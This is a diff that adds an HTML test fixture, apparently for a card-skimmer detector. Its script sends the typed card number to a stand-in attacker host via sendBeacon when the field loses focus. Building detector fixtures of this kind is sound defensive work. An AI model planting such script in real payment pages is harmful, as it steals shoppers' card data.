@@ -1,0 +1,25 @@
+<!doctype html>
+<html lang="en">
+  <head><meta charset="UTF-8" /><title>Blur beacon skimmer</title></head>
+  <body>
+    <form>
+      <label for="card">Card number</label>
+      <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+      <button type="button">Continue</button>
+    </form>
+    <script>
+      // SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer.
+      // Purpose: skimmer exfiltrating typed digits to its own (attacker)
+      // origin via sendBeacon on field blur. Must stay HIGH even though the
+      // destination is "the skimmer's own origin".
+      const field = document.querySelector("#card");
+      field.addEventListener("blur", () => {
+        navigator.sendBeacon(
+          "http://evil.other.test:8080/collect",
+          new Blob([field.value], { type: "text/plain" }),
+        );
+      });
+      window.__cgReady = true;
+    </script>
+  </body>
+</html>
